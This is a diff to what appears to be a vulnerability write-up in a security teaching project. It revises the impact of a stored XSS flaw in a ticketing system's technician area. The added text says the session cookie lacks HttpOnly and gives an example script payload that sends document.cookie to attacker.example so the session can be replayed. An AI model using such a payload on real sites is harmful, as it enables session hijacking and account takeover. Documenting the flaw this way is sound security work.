@@ -44,10 +44,20 @@ the script.
 
 ## Impact
 
-- **Session theft**: the operator session cookie is `HttpOnly` (so `document.cookie`
-  will not return it), but a payload can still perform **authenticated actions**
-  on behalf of the victim (CSRF-like, but from the trusted origin), exfiltrate
-  page content, redirect, keylog the login form, etc.
+- **Session theft**: the operator session cookie is **not** `HttpOnly`
+  (`controllers/auth/auth.go`, `sessionCookie`), so a payload can read it with
+  `document.cookie` and exfiltrate it:
+
+  ```html
+  <script>fetch('http://attacker.example/steal?c='+document.cookie)</script>
+  ```
+
+  The stolen `session_token` can then be replayed as an operator session. Over
+  plain HTTP it can also be sniffed off the wire (see the network-sniffing
+  exercise in [`../tutorial.md`](../tutorial.md)).
+- A payload can also perform **authenticated actions** on behalf of the victim
+  (CSRF-like, but from the trusted origin), exfiltrate page content, redirect,
+  keylog the login form, etc.
 - Every operator viewing the ticket list is affected — this is a
   self-propagating risk in the technician area.
 
